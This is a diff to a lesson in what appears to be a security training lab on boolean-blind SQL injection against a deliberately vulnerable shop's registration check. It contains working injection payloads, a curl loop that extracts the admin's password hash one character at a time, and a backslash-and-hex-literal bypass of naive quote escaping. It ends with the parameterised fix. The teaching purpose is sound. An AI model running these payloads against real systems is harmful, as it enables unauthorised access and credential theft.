@@ -22,13 +22,16 @@ guide-6-field: customer
 guide-6-submit: default
 guide-7-field: customer
 guide-7-submit: default
+guide-8-field: customer
+guide-8-submit: default
 guide-1-why: The `'` ends the username string, and `AND '1'='1` borrows the query's own closing quote. The condition is true, so the row for `erik.lund` is still found: "Already taken."
 guide-2-why: `'1'='2'` is false, so no row matches: "Available." The page now answers true or false for any condition we add.
 guide-3-why: `substring(password_hash,1,1)='f'` asks whether the hash's first character is `f`; `-- -` comments out the closing quote. "Taken" means yes.
 guide-4-why: The same question with `0`: "Available" means no. One question per guess, at most sixteen per hex character.
-guide-5-why: The loop asks for us: for each position it tries every hex digit and prints the one the page calls taken, so the hash comes out one character at a time.
+guide-5-why: The loop asks for us: for each position it tries every hex digit and prints the one the page calls taken, so the hash grows on screen one character at a time while the trace strip fills with its queries.
 guide-6-why: The naive fix escapes every `'` as `\'`, so the whole text is one username nobody has: "Available", even though `erik.lund` exists.
-guide-7-why: The shop turns our `\'` into `\\'`: an escaped backslash, then a quote that ends the string. The comparison with a number (`=102`, an `f`) needs no quotes, so the escaping has nothing to catch.
+guide-7-why: The shop turns our `\'` into `\\'`: an escaped backslash, then a quote that ends the string. The rest needs no quotes: `0x61646d696e` is `admin` and `0x66` is `f`, written in hex.
+guide-8-why: Fixed binds the name as a parameter, so the backslash, the quote and the `OR` are only characters of a username nobody has: "Available".
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html
 source: shop/src/variants/sqli-boolean-blind
 ---
@@ -77,14 +80,15 @@ Available: no. Sixteen possible characters, so at most sixteen questions per cha
 means 32 characters.
 
 **2. The same attack from the attacker box.** A loop asks the questions for us: for each of the
-first eight positions it tries every hex digit and prints the one the page calls "taken":
+first eight positions it tries every hex digit and prints the one the page calls "taken". Watch the
+trace strip while it runs: every question is one query, up to sixteen per character.
 
 ```attacker-terminal
 for i in $(seq 1 8); do for c in 0 1 2 3 4 5 6 7 8 9 a b c d e f; do curl -s -G http://shop:3000/v/sqli-boolean-blind/vulnerable/register --data-urlencode "customer=admin' AND substring(password_hash,$i,1)='$c' -- -" | grep -q 'already taken' && { printf %s "$c"; break; }; done; done; echo
 ```
 
-It prints `fa19d0b2`, the start of the admin's hash from the earlier lessons. (Change `seq 1 8`
-to `seq 1 32` for the whole hash.)
+The hash grows one character at a time, `f`, `fa`, `fa1` …, up to `fa19d0b2`, the start of the
+admin's hash from the earlier lessons. (Change `seq 1 8` to `seq 1 32` for the whole hash.)
 
 **3. Naive fix.** Switch to *Naive fix* (press `2`) and try the true condition again:
 
@@ -95,16 +99,28 @@ erik.lund' AND '1'='1
 "Available" even though `erik.lund` exists: the shop now escapes every `'` as `\'`, so the whole
 text is one username nobody has. The question can no longer be asked. But the escape character
 itself is not escaped. A backslash in front of the quote turns the shop's `\'` into `\\'`: an
-escaped backslash, then a quote that ends the string. And comparing numbers needs no quotes:
+escaped backslash, then a quote that ends the string. The rest of the question needs no quotes, because
+MySQL takes text written in hex: `0x61646d696e` is `admin` and `0x66` is `f`.
 
 ```victim
-x\' OR ascii(substring((SELECT password_hash FROM users WHERE id=1),1,1))=102 -- -
+x\' OR substring((SELECT password_hash FROM users WHERE username=0x61646d696e),1,1)=0x66 -- -
 ```
 
-"Already taken": the first character's code is 102, an `f`. With `=48` (a `0`) it says "available".
+"Already taken": the first character is an `f`. The shop built this query (the trace strip shows it):
 
-**4. Fixed.** Switch to *Fixed* (press `3`): `erik.lund` is taken and every payload is just a
-username nobody has.
+```sql
+SELECT 1 FROM users WHERE username = 'x\\' OR substring((SELECT password_hash FROM users WHERE username=0x61646d696e),1,1)=0x66 -- -'
+```
+
+With `0x30` (a `0`) it says "available": the oracle is back.
+
+**4. Fixed.** Switch to *Fixed* (press `3`) and ask the backslash question again:
+
+```victim
+x\' OR substring((SELECT password_hash FROM users WHERE username=0x61646d696e),1,1)=0x66 -- -
+```
+
+"Available": every payload is just a username nobody has, and `erik.lund` is still taken.
 
 ## Why
 
